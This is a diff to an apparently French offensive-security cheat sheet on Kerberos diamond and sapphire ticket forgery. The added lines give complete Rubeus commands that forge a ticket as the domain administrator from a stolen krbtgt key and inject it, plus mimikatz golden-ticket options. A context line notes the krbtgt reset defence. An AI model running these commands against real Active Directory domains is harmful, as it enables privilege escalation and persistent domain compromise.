@@ -39,5 +39,7 @@ sections:
       - "**Parade** : réinitialiser `krbtgt` deux fois — comme toujours après un vol de clé."
   - titre: Outils
     points:
-      - "`Rubeus diamond /aes256:<clé krbtgt> /user:utilisateur /password:motdepasse /createnetonly:1`"
-      - "Sapphire : `Rubeus sapphire` (même principe, PAC partiellement réécrit)."
+
+      - "`Rubeus.exe diamond /krbkey:<clé_AES256_krbtgt> /tgtdeleg /ticketuser:administrateur /ticketuserid:500 /groups:512 /ptt` — `/tgtdeleg` obtient un TGT de la session courante sans identifiant ; `/krbkey:` est la clé de `krbtgt`, pas celle de l'utilisateur ; `/sids:` pour ExtraSID."
+      - "Sans `/tgtdeleg`, avec les identifiants du compte courant : `Rubeus.exe diamond /krbkey:<clé_krbtgt> /user:utilisateur /password:motdepasse /enctype:aes /domain:domaine.lab /dc:dc01.domaine.lab /ticketuser:administrateur /ticketuserid:500 /groups:512 /ptt` (ou `/ntlm:`, `/aes256:`)."
+      - "Ticket **saphir** : un TGT légitime renouvelé avec la clé `krbtgt` (PAC signé par le vrai KDC, champs réels conservés). Rubeus n'a pas de commande `sapphire` ; l'approximation la plus proche est un `kerberos::golden` mimikatz avec les **vraies** valeurs du compte (`/id`, `/groups`, `/startoffset:-10`, `/endin:600`, `/renewmax:10080`)."
